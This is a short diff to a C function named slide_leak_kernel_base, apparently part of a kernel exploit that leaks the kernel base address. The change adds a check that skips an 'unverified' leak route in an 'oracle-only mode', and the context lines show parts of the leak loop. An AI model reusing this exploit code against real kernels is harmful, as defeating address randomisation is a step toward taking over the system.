@@ -819,6 +819,10 @@ int slide_leak_kernel_base(void) {
              (unsigned long long)(SLIDE_READ_PAIR_IMAGE + slide_slide),
              (unsigned long long)(SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + slide_slide));
 #endif
+  if (!target_unverified_route_enabled()) {
+    pr_warning("CHYC1 oracle-only mode: skipping unverified slide stamp route\n");
+    return 1;
+  }
   for (int attempt = 1; attempt <= SLIDE_MAX_ATTEMPTS; attempt++) {
 #ifdef SLIDE_MIRROR_MODE
     /* z3q: the walk only dereferences fake_lock as an all-zero empty
@@ -869,3 +873,4 @@ int slide_leak_kernel_base(void) {
 
   return 0;
 }
+
